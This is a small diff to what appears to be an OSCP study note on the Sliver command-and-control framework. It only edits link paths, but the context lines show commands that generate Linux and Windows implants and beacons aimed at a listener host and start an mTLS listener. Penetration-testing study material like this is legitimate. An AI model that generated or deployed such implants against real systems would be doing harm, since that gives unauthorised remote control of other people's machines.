@@ -29,7 +29,7 @@ generate --http <LHOST> --os linux --arch amd64 --save /tmp/         # HTTP(S) i
 generate beacon --mtls <LHOST>:443 --os windows --save /tmp/         # low-and-slow beacon
 ```
 
-Deliver the implant with any [[OSCP/Reference/Access-and-Transfers|file transfer]], then start a listener:
+Deliver the implant with any [[Access-and-Transfers|file transfer]], then start a listener:
 
 ```bash
 mtls --lport 443           # listen for mTLS implants
@@ -86,4 +86,4 @@ Pair `socks5 start` with `proxychains` — see the [[OSCP/Reference/Pivoting|piv
 
 ## See also
 
-- [[OSCP/Reference/Shells|Shells reference]] · [[OSCP/Reference/Pivoting|Pivoting reference]] · [[OSCP/Reference/Access-and-Transfers|Access & transfers]]
+- [[OSCP/Reference/Shells|Shells reference]] · [[OSCP/Reference/Pivoting|Pivoting reference]] · [[Access-and-Transfers|Access & transfers]]
